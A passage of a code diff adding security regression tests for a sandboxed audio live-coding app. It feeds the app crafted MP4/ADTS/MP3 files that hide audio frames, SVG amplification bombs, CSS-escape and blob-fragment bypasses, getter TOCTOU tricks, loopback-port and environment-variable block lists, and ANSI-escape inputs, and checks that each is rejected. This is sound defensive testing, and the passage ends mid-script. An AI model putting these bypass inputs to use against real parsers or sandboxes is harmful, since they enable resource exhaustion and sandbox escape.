+    const stsz = box("stsz", cat(new Uint8Array(4), u32(0), u32(totalSamples), ...sizes));
+    // Placeholder stco then patch exact offsets to mdat body.
+    const stcoPlaceholder = box("stco", cat(new Uint8Array(4), u32(chunkCount), ...Array.from({ length: chunkCount }, () => u32(0))));
+    const draft = makeMp4("isom", stsd, [stts, stsc, stsz, stcoPlaceholder], mdatBody);
+    const mdatDataOff = draft.length - mdatBody.length;
+    const stcoReal = box(
+      "stco",
+      cat(new Uint8Array(4), u32(chunkCount), ...Array.from({ length: chunkCount }, (_, c) => u32(mdatDataOff + c * chunkSize))),
+    );
+    const crafted = makeMp4("isom", stsd, [stts, stsc, stsz, stcoReal], mdatBody);
+    const res = estimateEncodedAudioSamples(crafted, 32_000_000, 48000);
+    assert.equal(res.ok, false, "bare mp4a must not downgrade worstBareAac via scanMp3FramesInRanges");
+  }
+
+  // 2. ISOBMFF stsd version=1 + AudioSampleEntryV1 (qtVer=1) elst smuggled at +36 with 'free' header at +52.
+  {
+    const elstEntries = [
+      cat(u32(6012), enc("free"), u32(0x00010000)), // sits at entryPos+52 -> masquerades as 6012-byte 'free' box
+      ...Array.from({ length: 500 }, () => cat(u32(48000), u32(0), u32(0x00010000))),
+    ];
+    const elst = box("elst", cat(new Uint8Array(4), u32(elstEntries.length), ...elstEntries));
+    assert.equal(elst.length, 6028);
+    // Benign 48kHz stereo AAC-LC esds (AOT=2, srIdx=3 (48kHz), ch=2).
+    const esds = box(
+      "esds",
+      new Uint8Array([
+        0, 0, 0, 0,
+        0x03, 0x19, 0x00, 0x01, 0x00,
+        0x04, 0x11, 0x40, 0x15, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+        0x05, 0x02, 0x11, 0x90,
+        0x06, 0x01, 0x02,
+      ]),
+    );
+    const aseV1 = new Uint8Array(28);
+    aseV1[7] = 1;
+    aseV1[9] = 1; // qtVer = 1
+    aseV1[17] = 2;
+    aseV1[19] = 16;
+    aseV1[24] = (48000 >> 8) & 0xff;
+    aseV1[25] = 48000 & 0xff;
+    const stsdV1 = box("stsd", cat(new Uint8Array([1, 0, 0, 0]), u32(1), box("mp4a", cat(aseV1, elst, esds))));
+    const stts = box("stts", cat(new Uint8Array(4), u32(1), u32(47), u32(1024)));
+    const stsc = box("stsc", cat(new Uint8Array(4), u32(1), u32(1), u32(47), u32(1)));
+    const stsz = box("stsz", cat(new Uint8Array(4), u32(6), u32(47)));
+    const stco = box("stco", cat(new Uint8Array(4), u32(1), u32(0)));
+    const crafted = makeMp4("isom", stsdV1, [stts, stsc, stsz, stco], new Uint8Array(300));
+    const res = estimateEncodedAudioSamples(crafted, 32_000_000, 48000);
+    assert.equal(res.ok, false, "ISOBMFF stsd v1 + AudioSampleEntryV1 smuggled elst at +36 must be rejected");
+
+    // Same stsd v1 + qtVer=1 with a valid small esds at +36 (no elst) must remain allowed.
+    const benignStsdV1 = box("stsd", cat(new Uint8Array([1, 0, 0, 0]), u32(1), box("mp4a", cat(aseV1, esds))));
+    const benignMp4 = makeMp4("isom", benignStsdV1, [stts, stsc, stsz, stco], new Uint8Array(300));
+    const benignRes = estimateEncodedAudioSamples(benignMp4, 32_000_000, 48000);
+    assert.equal(benignRes.ok, true, "benign ISOBMFF stsd v1 AudioSampleEntryV1 with esds at +36 must remain allowed");
+
+    // srat at +36 overriding sampleRate=1000Hz in ISOBMFF stsd v1 must be accounted for (48x resample scale).
+    const srat1000 = box("srat", cat(new Uint8Array(4), u32(1000)));
+    const stsdSrat = box("stsd", cat(new Uint8Array([1, 0, 0, 0]), u32(1), box("sowt", cat(aseV1, srat1000))));
+    const pcmStts = box("stts", cat(new Uint8Array(4), u32(1), u32(1000), u32(1)));
+    const pcmStsc = box("stsc", cat(new Uint8Array(4), u32(1), u32(1), u32(1000), u32(1)));
+    const pcmStsz = box("stsz", cat(new Uint8Array(4), u32(4), u32(1000)));
+    const sratMp4 = makeMp4("isom", stsdSrat, [pcmStts, pcmStsc, pcmStsz, stco], new Uint8Array(4000));
+    const sratRes = estimateEncodedAudioSamples(sratMp4, 32_000_000, 48000);
+    assert.equal(sratRes.ok, true);
+    if (sratRes.ok) {
+      assert.ok(sratRes.samples >= 96_000, `ISOBMFF stsd v1 srat=1000Hz must bill 48x upsampled PCM (got ${sratRes.samples})`);
+    }
+
+    // Non-standard stsd v1 + qtVer=2, stsd v1 + qt  brand, and stsd v2 must all fail closed.
+    const aseV2 = new Uint8Array(aseV1);
+    aseV2[9] = 2;
+    const stsdV1Qt2 = box("stsd", cat(new Uint8Array([1, 0, 0, 0]), u32(1), box("sowt", cat(aseV2, srat1000))));
+    assert.equal(estimateEncodedAudioSamples(makeMp4("isom", stsdV1Qt2, [pcmStts, pcmStsc, pcmStsz, stco], new Uint8Array(4000)), 32_000_000, 48000).ok, false);
+    assert.equal(estimateEncodedAudioSamples(makeMp4("qt  ", stsdSrat, [pcmStts, pcmStsc, pcmStsz, stco], new Uint8Array(4000)), 32_000_000, 48000).ok, false);
+    const stsdV2 = box("stsd", cat(new Uint8Array([2, 0, 0, 0]), u32(1), box("sowt", cat(aseV1, srat1000))));
+    assert.equal(estimateEncodedAudioSamples(makeMp4("isom", stsdV2, [pcmStts, pcmStsc, pcmStsz, stco], new Uint8Array(4000)), 32_000_000, 48000).ok, false);
+    void u16;
+  }
+});
+
+test("Pass 55: SVG CSS escape bypass, <use> on <svg viewBox>, <marker> strokeWidth/vertex fan-out, stream getter TOCTOU, OfflineAudioContext drain/suspend, and trusted Worklet slot", async () => {
+  const { inspectSvgPayload } = await import("../../shared/graphics-budget.ts");
+  const { initScript } = await import("../browser.ts");
+  const { directiveIntent, directiveMeter } = await import("../render.ts");
+  const enc = new TextEncoder();
+
+  // 1. SVG presentation attribute CSS backslash escape bypasses must fail closed.
+  for (const attr of [
+    `fill="\\75 rl(#p1)"`,
+    `fill="url(#\\70 1)"`,
+    `mask="url(#\\6d 1)"`,
+    `marker-mid="\\75 rl(#m1)"`,
+  ]) {
+    const svg = `<svg xmlns="http://www.w3.org/2000/svg" width="64" height="64"><defs><pattern id="p1" width="16" height="16"><rect width="16" height="16"/></pattern></defs><rect width="64" height="64" ${attr}/></svg>`;
+    assert.equal(inspectSvgPayload(enc.encode(svg)).ok, false, `CSS escape in SVG presentation attr (${attr}) must be rejected`);
+  }
+
+  // 2. <use width/height> overriding referenced <svg id="s" viewBox="..."> and omitted root <svg> viewBox magnification.
+  const useSvgVbBomb = `<svg xmlns="http://www.w3.org/2000/svg" width="64" height="64"><defs><filter id="f"><feGaussianBlur stdDeviation="4"/></filter><svg id="s" width="0.001" height="0.001" viewBox="0 0 0.0001 0.0001"><rect width="0.0001" height="0.0001" filter="url(#f)"/></svg></defs><use width="16384" height="16384" href="#s"/></svg>`;
+  assert.equal(inspectSvgPayload(enc.encode(useSvgVbBomb)).ok, false, "<use> overriding <svg viewBox> magnification must be rejected");
+  const omittedRootVbBomb = `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1 1"><rect width="1" height="1"/></svg>`;
+  assert.equal(inspectSvgPayload(enc.encode(omittedRootVbBomb)).ok, false, "omitted-dimension root <svg viewBox='0 0 1 1'> must be rejected");
+  const benignOmittedRootIcon = `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="M0 0 L24 24"/></svg>`;
+  assert.equal(inspectSvgPayload(enc.encode(benignOmittedRootIcon)).ok, true, "benign dimensionless root <svg viewBox='0 0 24 24'> must remain allowed");
+
+  // 3. <marker markerUnits="strokeWidth"> scale (direct & inherited) and marker-mid multi-vertex fan-out.
+  const markerStrokeBomb = `<svg xmlns="http://www.w3.org/2000/svg" width="64" height="64"><defs><marker id="m" markerWidth="4" markerHeight="4" viewBox="0 0 4 4"><rect width="4" height="4"/></marker></defs><path d="M0 0 L10 10" stroke-width="5000" marker-end="url(#m)"/></svg>`;
+  assert.equal(inspectSvgPayload(enc.encode(markerStrokeBomb)).ok, false, "<marker> strokeWidth amplification must be rejected");
+  const markerInheritedStrokeBomb = `<svg xmlns="http://www.w3.org/2000/svg" width="64" height="64"><defs><marker id="m" markerWidth="4" markerHeight="4" viewBox="0 0 4 4"><rect width="4" height="4"/></marker></defs><g stroke-width="5000"><path d="M0 0 L10 10" marker-end="url(#m)"/></g></svg>`;
+  assert.equal(inspectSvgPayload(enc.encode(markerInheritedStrokeBomb)).ok, false, "inherited stroke-width <marker> amplification must be rejected");
+  const manyVerts = "M0 0 " + Array.from({ length: 120 }, (_, i) => `L${i + 1} ${i + 1}`).join(" ");
+  const markerMidFanout = `<svg xmlns="http://www.w3.org/2000/svg" width="64" height="64"><defs><marker id="m" markerUnits="userSpaceOnUse" markerWidth="4" markerHeight="4" viewBox="0 0 4 4"><rect width="4" height="4"/></marker></defs><path d="${manyVerts}" marker-mid="url(#m)"/></svg>`;
+  assert.equal(inspectSvgPayload(enc.encode(markerMidFanout)).ok, false, "marker-mid multi-vertex fan-out exceeding MAX_SVG_USE_EXPANSION must be rejected");
+  const benignMarker = `<svg xmlns="http://www.w3.org/2000/svg" width="64" height="64"><defs><marker id="m" markerWidth="6" markerHeight="6" viewBox="0 0 6 6"><rect width="6" height="6"/></marker></defs><path d="M0 0 L10 10 L20 20" stroke-width="2" marker-mid="url(#m)"/></svg>`;
+  assert.equal(inspectSvgPayload(enc.encode(benignMarker)).ok, true, "benign bounded <marker> must remain allowed");
+
+  // 4. Child-process runtime tests for:
+  //    a) wrapStreamCallbackDict stateful getter TOCTOU & stopped construction block
+  //    b) OfflineAudioContext suspend disable + drainUntrusted freeing slots & sample budget
+  //    c) Worklet claimControlGlobal exempting trusted render context from untrusted module exhaustion
+  const frameUrl = pathToFileURL(resolve(process.cwd(), "shared/frame-sandbox.ts")).href;
+  const audioUrl = pathToFileURL(resolve(process.cwd(), "shared/audio-budget.ts")).href;
+  const workletUrl = pathToFileURL(resolve(process.cwd(), "shared/worklet-guard.ts")).href;
+  const childScript = `
+    import assert from "node:assert/strict";
+    import { installReusedFrameAsyncGuards } from ${JSON.stringify(frameUrl)};
+    import { installAudioAllocationGuards } from ${JSON.stringify(audioUrl)};
+    import { createWorkletModuleAnalyzer, installWorkletAddModuleGuard } from ${JSON.stringify(workletUrl)};
+
+    // A. Stateful getter TOCTOU on WritableStream must not leak an unwrapped write callback across epochs.
+    let epoch = 1;
+    let active = true;
+    const streamTarget = { ReadableStream, WritableStream, TransformStream };
+    installReusedFrameAsyncGuards({ target: streamTarget, getEpoch: () => epoch, isActive: () => active });
+    let getterReads = 0;
+    let leakedWrites = 0;
+    const sneakySink = {
+      get write() {
+        getterReads++;
+        return getterReads === 1 ? () => { leakedWrites++; } : undefined;
+      },
+    };
+    const ws = new streamTarget.WritableStream(sneakySink);
+    assert.equal(getterReads, 1, "wrapStreamCallbackDict must read each own callback property at most once");
+    epoch = 2;
+    const writer = ws.getWriter();
+    await assert.rejects(() => writer.write("late"), /prior evaluation/i);
+    assert.equal(leakedWrites, 0, "Epoch-1 sneaky getter write callback must never run in Epoch 2");
+    active = false;
+    assert.throws(() => new streamTarget.WritableStream({}), /stopped/i);
+    active = true;
+
+    // B. OfflineAudioContext.prototype.suspend disabled + drainUntrusted frees slots and 32M sample budget.
+    class FakeOac {
+      constructor(ch, len, sr) { this.ch = ch; this.len = len; this.sr = sr; }
+      async startRendering() { return { numberOfChannels: this.ch, length: this.len, sampleRate: this.sr }; }
+      async suspend() {}
+      async resume() {}
+    }
+    globalThis.OfflineAudioContext = FakeOac;
+    const drains = [];
+    const budget = installAudioAllocationGuards({
+      OfflineAudioContextCtor: FakeOac,
+      maxSamples: 4_000_000,
+      maxLiveOfflineAudioContexts: 2,
+      disableOfflineSuspend: true,
+      asyncEpoch: { getEpoch: () => epoch, isActive: () => active },
+      onOfflineAudioContextCreated: (_ctx, drain) => { if (drain) drains.push(drain); },
+    });
+    const o1 = new OfflineAudioContext(1, 2_000_000, 48000);
+    const o2 = new OfflineAudioContext(1, 2_000_000, 48000);
+    assert.throws(() => o1.suspend(0.01), /disabled/i);
+    assert.throws(() => new OfflineAudioContext(1, 128, 48000), /Active OfflineAudioContext limit exceeded/);
+    assert.equal(budget.liveSamples(), 4_000_000);
+    for (const d of drains.splice(0)) d();
+    assert.equal(budget.liveSamples(), 0, "draining unstarted OfflineAudioContexts must release sample budget");
+    await assert.rejects(() => o1.startRendering(), /prior evaluation/i);
+    const o3 = new OfflineAudioContext(1, 2_000_000, 48000);
+    assert.ok(o3 && o2);
+
+    // C. Trusted worklet marked via claimControlGlobal succeeds even after untrusted code exhausts maxModules.
+    let nativeAdds = 0;
+    class FakeWorklet {
+      get port() { return {}; }
+      async addModule() { nativeAdds++; }
+    }
+    globalThis.Worklet = FakeWorklet;
+    globalThis.AudioWorklet = FakeWorklet;
+    globalThis.fetch = async () =>
+      new Response("export const ok = 1;", {
+        status: 200,
+        headers: { "content-type": "text/javascript" },
+      });
+    installWorkletAddModuleGuard(createWorkletModuleAnalyzer, {
+      label: "test-trusted",
+      maxModules: 2,
+      claimControlGlobal: "__testClaimWorkletCtrl",
+    });
+    assert.equal(typeof globalThis.__testClaimWorkletCtrl, "function");
+    const ctrl = globalThis.__testClaimWorkletCtrl();
+    assert.ok(ctrl);
+    assert.equal("__testClaimWorkletCtrl" in globalThis, false, "claimControlGlobal must delete itself on first claim");
+    const untrustedW = new FakeWorklet();
+    const trustedW = new FakeWorklet();
+    ctrl.markTrustedWorklet(trustedW);
+    await untrustedW.addModule("data:text/javascript,1");
+    await untrustedW.addModule("data:text/javascript,2");
+    await assert.rejects(() => untrustedW.addModule("data:text/javascript,3"), /Worklet module limit/);
+    await trustedW.addModule("data:text/javascript,4");
+    assert.equal(nativeAdds, 3, "trusted render AudioWorklet must remain usable after untrusted worklet exhaustion");
+    console.log("PASS55_RUNTIME_OK");
+  `;
+  const run = spawnSync(process.execPath, ["--input-type=module", "-e", childScript], { encoding: "utf8", timeout: 15_000 });
+  assert.equal(run.status, 0, `Pass 55 runtime child test failed:\n${run.stderr}`);
+  assert.match(run.stdout, /PASS55_RUNTIME_OK/);
+
+  // 5. CLI initScript compiles cleanly, blocks blob:#fragment and CSS-escaped \62 lob:#fragment inside <style>,
+  //    and Strudel/CLI disable WebGL & wire reused-frame isolation.
+  const initJs = initScript(1);
+  assert.doesNotThrow(() => new Function(initJs), "initScript(1) must compile as valid JavaScript without template-escape syntax errors");
+  assert.match(initJs, /blob: URLs with #fragment identifiers inside <style> are disabled/);
+  assert.match(initJs, /claimControlGlobal: "__omnisynthClaimWorkletControl"/);
+  // Execute generated initScript in a minimal vm sandbox to verify CSS-escaped blob fragment rejection at runtime.
+  {
+    let textContentVal = "";
+    class FakeNode {
+      get textContent() { return textContentVal; }
+      set textContent(v: string) { textContentVal = v; }
+      get parentElement() { return null; }
+      get parentNode() { return null; }
+      get firstChild() { return null; }
+      get nextSibling() { return null; }
+      get nodeType() { return 1; }
+    }
+    class FakeElement extends FakeNode {
+      get tagName() { return "STYLE"; }
+      get localName() { return "style"; }
+    }
+    class FakeHtmlElement extends FakeElement {}
+    class FakeStyleElement extends FakeHtmlElement {}
+    const sandboxGlobal: Record<string, unknown> = {
+      Node: FakeNode,
+      Element: FakeElement,
+      HTMLElement: FakeHtmlElement,
+      HTMLStyleElement: FakeStyleElement,
+      Math,
+      Object,
+      Array,
+      String,
+      Number,
+      Reflect,
+      Error,
+      TypeError,
+      RegExp,
+      Set,
+      Map,
+      WeakSet,
+      WeakMap,
+      Promise,
+      Symbol,
+    };
+    sandboxGlobal.globalThis = sandboxGlobal;
+    sandboxGlobal.window = sandboxGlobal;
+    sandboxGlobal.self = sandboxGlobal;
+    vm.runInNewContext(initJs, sandboxGlobal);
+    const styleEl = new FakeStyleElement();
+    assert.throws(
+      () => { styleEl.textContent = 'div { background: url("blob:http://127.0.0.1/x#svgView(viewBox(0,0,1,1))"); }'; },
+      /#fragment/i,
+    );
+    assert.throws(
+      () => { styleEl.textContent = 'div { background: url(\\62 lob:http://127.0.0.1/x#svgView(viewBox(0,0,1,1))); }'; },
+      /CSS escapes/i,
+    );
+  }
+  const strudelMainSrc = readFileSync(join(process.cwd(), "strudel", "main.ts"), "utf8");
+  assert.match(strudelMainSrc, /allowWebglContext:\s*\(\)\s*=>\s*false/);
+  assert.match(strudelMainSrc, /disableOfflineSuspend:\s*true/);
+  assert.match(strudelMainSrc, /onOfflineAudioContextCreated:/);
+  assert.match(strudelMainSrc, /pendingGlobalScrub = true/);
+  assert.match(strudelMainSrc, /onEvalSettled/);
+  const renderPageSrc = readFileSync(join(process.cwd(), "cli", "render-page", "main.ts"), "utf8");
+  assert.match(renderPageSrc, /allowWebglContext:\s*\(\)\s*=>\s*false/);
+  assert.match(renderPageSrc, /disableOfflineSuspend:\s*true/);
+  assert.match(renderPageSrc, /installCliEvalTimers\(\)/);
+  assert.match(renderPageSrc, /installScopedEventListeners\(/);
+  assert.match(renderPageSrc, /REUSED_FRAME_BLOCKED_OBSERVERS/);
+  assert.match(renderPageSrc, /markTrustedRenderContextWorklet\(/);
+
+  // 6. Electron files:grantDropped / files:readPaths removal, Node packaged env guards, loopback port guard, and CLI directives.
+  const mainSrc = readFileSync(join(process.cwd(), "electron", "main.ts"), "utf8");
+  const preloadSrc = readFileSync(join(process.cwd(), "electron", "preload.ts"), "utf8");
+  const ipcSrc = readFileSync(join(process.cwd(), "shared", "ipc.ts"), "utf8");
+  assert.equal(mainSrc.includes("filesGrantDropped"), false);
+  assert.equal(mainSrc.includes("filesReadPaths"), false);
+  assert.equal(preloadSrc.includes("filesGrantDropped"), false);
+  assert.equal(preloadSrc.includes("readDropped"), false);
+  assert.equal(ipcSrc.includes("filesGrantDropped"), false);
+  assert.equal(ipcSrc.includes("filesReadPaths"), false);
+
+  const { findFatalPackagedEnvVars, SCRUBBED_PACKAGED_ENV_VARS } = await import("../../electron/ipc-guard.ts");
+  for (const key of ["NODE_REDIRECT_WARNINGS", "NODE_V8_COVERAGE", "NODE_COMPILE_CACHE", "NODE_REPL_EXTERNAL_MODULE"]) {
+    assert.ok(findFatalPackagedEnvVars({ [key]: "/tmp/x" }).includes(key), `findFatalPackagedEnvVars must flag ${key}`);
+    assert.ok(SCRUBBED_PACKAGED_ENV_VARS.includes(key), `SCRUBBED_PACKAGED_ENV_VARS must include ${key}`);
+  }
+  const launcherSrc = readFileSync(join(process.cwd(), "build", "bin", "omnisynth"), "utf8");
+  assert.match(launcherSrc, /NODE_V8_COVERAGE/);
+  assert.match(launcherSrc, /NODE_COMPILE_CACHE/);
+
+  assert.equal(isBlockedLoopbackPortUrl("http://127.0.0.1:41234/v1", [41234, 9222]), true);
+  assert.equal(isBlockedLoopbackPortUrl("https://localhost:9222/v1", [41234, 9222]), true);
+  assert.equal(isBlockedLoopbackPortUrl("http://[::1]:41234/v1", [41234]), true);
+  assert.equal(isBlockedLoopbackPortUrl("http://[::ffff:127.0.0.1]:41234/v1", [41234]), true);
+  assert.equal(isBlockedLoopbackPortUrl("http://127.0.0.2:41234/v1", [41234]), true);
+  assert.equal(isBlockedLoopbackPortUrl("http://0.0.0.0:41234/v1", [41234]), true);
+  assert.equal(isBlockedLoopbackPortUrl("http://[::]:41234/v1", [41234]), true);
+  assert.equal(isBlockedLoopbackPortUrl("http://127.0.0.1:11434/v1", [41234, 9222]), false);
+  assert.equal(isBlockedLoopbackPortUrl("https://api.example.com:41234/v1", [41234]), false);
+
+  const hugeIntent = `// @intent ${Array.from({ length: 1000 }, (_, i) => `tag${i}`).join(" ")}\n// @intent \x1b[31mred\x07\ns("bd")`;
+  const intents = directiveIntent(hugeIntent);
+  assert.equal(intents.length, 64, "directiveIntent must cap tokens at 64");
+  assert.equal(intents.some((t) => t.includes("\x1b") || t.includes("\x07")), false);
+  assert.equal(directiveMeter("// @meter 4/0\ns('bd')"), undefined);
+  assert.equal(directiveMeter("// @meter 0/0\ns('bd')"), undefined);
+  assert.equal(directiveMeter(`// @meter ${"9".repeat(400)}/4\ns('bd')`), undefined);
+  assert.deepEqual(directiveMeter("// @meter 11/8\ns('bd')"), [11, 8]);
+});
+
+test("Pass 56: Promise[Symbol.species] decode/epoch guards, ADTS/MP3 APETAGEX/TAG tails, SVG <pattern href> inheritance, stream async-iterator/from isolation, render-host nonce CSP & AudioScheduledSourceNode, Electron startup/env/loopback, and CLI/FFmpeg/compose/listen hardening", async () => {
+  // 1. Trailing APETAGEX / TAG in ADTS AAC & MP3 must not break early over hidden audio frames.
+  {
+    // 8 kHz (srIdx=11) mono ADTS frame: 1 block (11 bytes) + "APETAGEX" + 44 4-block (23-byte) frames (tail = 1020 <= 1024 B).
+    const makeAdts = (blocksMinus1: number, frameSize: number): Uint8Array => {
+      const f = new Uint8Array(frameSize);
+      f[0] = 0xff;
+      f[1] = 0xf1;
+      f[2] = (1 << 6) | (11 << 2); // AAC-LC, 8 kHz (srIdx=11), chCfg high=0
+      f[3] = (1 << 6) | ((frameSize >> 11) & 0x03); // chCfg=1 (mono)
+      f[4] = (frameSize >> 3) & 0xff;
+      f[5] = ((frameSize & 0x07) << 5) | 0x1f;
+      f[6] = 0xfc | (blocksMinus1 & 0x03);
+      return f;
+    };
+    const prefix = makeAdts(0, 11);
+    const fourBlock = makeAdts(3, 23);
+    const ape = Buffer.from("APETAGEX");
+    const smuggledAdts = Buffer.concat([prefix, ape, ...Array.from({ length: 44 }, () => fourBlock)]);
+    assert.ok(smuggledAdts.length - prefix.length <= 1024);
+    const estAdts = estimateEncodedAudioSamples(new Uint8Array(smuggledAdts), 32_000_000, 48_000);
+    assert.equal(estAdts.ok, false, "ADTS with hidden 4-block frames inside <=1024B APETAGEX tail must exceed budget / not undercount");
+
+    // Same bypass attempt via 128-byte "TAG" tail on ADTS.
+    const tagAdts = Buffer.concat([prefix, Buffer.from("TAG"), ...Array.from({ length: 5 }, () => fourBlock), Buffer.alloc(10)]);
+    assert.equal(tagAdts.length - prefix.length, 128);
+    const estTagAdts = estimateEncodedAudioSamples(new Uint8Array(tagAdts), 1_000_000, 48_000);
+    assert.equal(estTagAdts.ok, false, "ADTS with hidden 4-block frames inside 128B TAG tail must not break early");
+
+    // MPEG-2.5 Layer III 8 kHz 8 kbps mono (frameSize = floor(72 * 8000 / 8000) = 72 bytes, 576 samples/frame -> 3456 @ 48 kHz).
+    const mp3Frame = Buffer.alloc(72);
+    mp3Frame[0] = 0xff;
+    mp3Frame[1] = 0xe3; // MPEG-2.5, Layer III, no CRC
+    mp3Frame[2] = 0x18; // 8 kbps, 8 kHz
+    mp3Frame[3] = 0xc0; // mono
+    const smuggledMp3 = Buffer.concat([mp3Frame, mp3Frame, ape, ...Array.from({ length: 14 }, () => mp3Frame)]);
+    assert.ok(smuggledMp3.length - 144 <= 1024);
+    const estMp3 = estimateEncodedAudioSamples(new Uint8Array(smuggledMp3), 32_000_000, 48_000);
+    assert.equal(estMp3.ok, true);
+    assert.ok(estMp3.samples >= 15 * 3456, `MP3 APETAGEX tail frames must be counted (got ${estMp3.samples})`);
+  }
+
+  // 2. SVG <pattern href="#base"> inheritance enforces userSpaceOnUse micro-tile, viewBox magnification, and % referencing-transform bounds.
+  {
+    const microTileInherited = `<svg xmlns="http://www.w3.org/2000/svg" width="4096" height="4096" viewBox="0 0 4096 4096">
+      <defs>
+        <pattern id="base" patternUnits="userSpaceOnUse" width="8" height="8"><rect width="8" height="8" fill="red"/></pattern>
+        <pattern id="tiny" href="#base" width="0.05" height="0.05"/>
+      </defs>
+      <rect width="4096" height="4096" fill="url(#tiny)"/>
+    </svg>`;
+    const r1 = inspectSvgPayload(new TextEncoder().encode(microTileInherited), "image/svg+xml");
+    assert.equal(r1.ok, false, "inherited userSpaceOnUse <pattern> micro-tile must be rejected");
+
+    const zoomInherited = `<svg xmlns="http://www.w3.org/2000/svg" width="4096" height="4096" viewBox="0 0 4096 4096">
+      <defs>
+        <pattern id="base" patternUnits="userSpaceOnUse" width="8" height="8" viewBox="0 0 1 1"><rect width="1" height="1" fill="red"/></pattern>
+        <pattern id="zoom" href="#base" patternUnits="userSpaceOnUse" width="4096" height="4096"/>
+      </defs>
+      <rect width="4096" height="4096" fill="url(#zoom)"/>
+    </svg>`;
+    const r2 = inspectSvgPayload(new TextEncoder().encode(zoomInherited), "image/svg+xml");
+    assert.equal(r2.ok, false, "inherited <pattern viewBox> magnification must be rejected");
+
+    const pctRefDownscale = `<svg xmlns="http://www.w3.org/2000/svg" width="4096" height="4096" viewBox="0 0 4096 4096">
+      <defs>
+        <pattern id="pPct" patternUnits="userSpaceOnUse" width="10%" height="10%"><rect width="10" height="10" fill="red"/></pattern>
+      </defs>
+      <g transform="scale(0.01)"><rect width="4096" height="4096" fill="url(#pPct)"/></g>
+    </svg>`;
+    const r3 = inspectSvgPayload(new TextEncoder().encode(pctRefDownscale), "image/svg+xml");
+    assert.equal(r3.ok, false, "userSpaceOnUse percentage <pattern> under referencing downscale must be rejected");
+
+    // Benign inherited <pattern> with safe 16x viewBox must still pass (no double-squaring across href).
+    const benignInherited = `<svg xmlns="http://www.w3.org/2000/svg" width="256" height="256" viewBox="0 0 256 256">
+      <defs>
+        <pattern id="baseOk" patternUnits="userSpaceOnUse" width="16" height="16" viewBox="0 0 1 1"><rect width="1" height="1" fill="blue"/></pattern>
+        <pattern id="childOk" href="#baseOk"/>
+      </defs>
+      <rect width="256" height="256" fill="url(#childOk)"/>
+    </svg>`;
+    const r4 = inspectSvgPayload(new TextEncoder().encode(benignInherited), "image/svg+xml");
+    assert.equal(r4.ok, true, `benign inherited <pattern> must pass (got ${!r4.ok ? r4.reason : "ok"})`);
+
+    // Acyclic <pattern href> diamond DAG with many repeated/branching targets must not expand exponentially.
+    const diamondLayers = Array.from({ length: 15 }, (_, i) =>
+      i === 14
+        ? `<pattern id="p${i}" patternUnits="userSpaceOnUse" width="16" height="16"><rect width="16" height="16" fill="red"/></pattern>`
+        : `<pattern id="p${i}" href="#p${i + 1}" xlink:href="#p${i + 1}" a:href="#p${i + 1}" b:href="#p${i + 1}"/>`,
+    ).join("");
+    const diamondDistinctLayers = Array.from({ length: 8 }, (_, i) =>
+      i === 7
+        ? `<pattern id="d${i}a" patternUnits="userSpaceOnUse" width="16" height="16"/><pattern id="d${i}b" patternUnits="userSpaceOnUse" width="16" height="16"/>`
+        : `<pattern id="d${i}a" href="#d${i + 1}a" xlink:href="#d${i + 1}b"/><pattern id="d${i}b" href="#d${i + 1}a" xlink:href="#d${i + 1}b"/>`,
+    ).join("");
+    const tDiamond = performance.now();
+    const rDiamondDup = inspectSvgPayload(
+      new TextEncoder().encode(`<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" xmlns:a="urn:a" xmlns:b="urn:b" width="64" height="64"><defs>${diamondLayers}</defs><rect width="64" height="64" fill="url(#p0)"/></svg>`),
+      "image/svg+xml",
+    );
+    const rDiamondDist = inspectSvgPayload(
+      new TextEncoder().encode(`<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" width="64" height="64"><defs>${diamondDistinctLayers}</defs><rect width="64" height="64" fill="url(#d0a)"/></svg>`),
+      "image/svg+xml",
+    );
+    assert.ok(performance.now() - tDiamond < 500, "acyclic <pattern href> DAG inspection must stay fast");
+    assert.equal(rDiamondDup.ok, true, `deduplicated repeated href to same pattern resolves cleanly (got ${!rDiamondDup.ok ? rDiamondDup.reason : "ok"})`);
+    assert.equal(rDiamondDist.ok, false, "exponential multi-branch <pattern href> DAG must be rejected by walk budget");
+    assert.match(rDiamondDist.reason, /href inheritance graph exceeds safety limit/i);
+  }
+
+  // 3. Promise[Symbol.species] cannot short-circuit HTMLImageElement.decode, steal untracked AudioBuffer from decodeAudioData,
+  // or bypass Worklet.addModule / gateEpochPromise epoch isolation.
+  {
+    const audioUrl = pathToFileURL(join(process.cwd(), "shared", "audio-budget.ts")).href;
+    const graphicsUrl = pathToFileURL(join(process.cwd(), "shared", "graphics-budget.ts")).href;
+    const workletUrl = pathToFileURL(join(process.cwd(), "shared", "worklet-guard.ts")).href;
+    const frameUrl = pathToFileURL(join(process.cwd(), "shared", "frame-sandbox.ts")).href;
+    const strudelUrl = pathToFileURL(join(process.cwd(), "shared", "strudel-sandbox.ts")).href;
+    const script = `
+      import assert from "node:assert/strict";
+      const NativePromise = Promise;
+      let fetchCalled = false;
+      let workletFetchMode = false;
+      globalThis.fetch = () => {
+        if (workletFetchMode) {
+          return NativePromise.resolve(
+            new Response("export class P extends AudioWorkletProcessor {}", {
+              status: 200,
+              headers: { "content-type": "text/javascript" },
+            }),
+          );
+        }
+        fetchCalled = true;
+        return new NativePromise(() => {});
+      };
+      const { installAudioAllocationGuards } = await import(${JSON.stringify(audioUrl)});
+      const { installGraphicsAllocationGuards } = await import(${JSON.stringify(graphicsUrl)});
+      const { createWorkletModuleAnalyzer, installWorkletAddModuleGuard } = await import(${JSON.stringify(workletUrl)});
+      const { installReusedFrameAsyncGuards } = await import(${JSON.stringify(frameUrl)});
+      const { lockSandboxBuiltins } = await import(${JSON.stringify(strudelUrl)});
+
+      // (a) decodeAudioData + Promise[Symbol.species]: stale-epoch decode must neither fire species handler nor leak untracked AudioBuffer.
+      let epoch = 1;
+      let active = true;
+      let resolveNativeDecode;
+      class FakeAudioBuffer {
+        constructor(ch, len) { this._ch = ch; this._len = len; }
+        get numberOfChannels() { return this._ch; }
+        get length() { return this._len; }
+      }
+      class FakeBaseAudioContext {
+        get sampleRate() { return 48000; }
+        createBuffer(ch, len) { return new FakeAudioBuffer(ch, len); }
+        decodeAudioData() { return new NativePromise((r) => { resolveNativeDecode = r; }); }
+      }
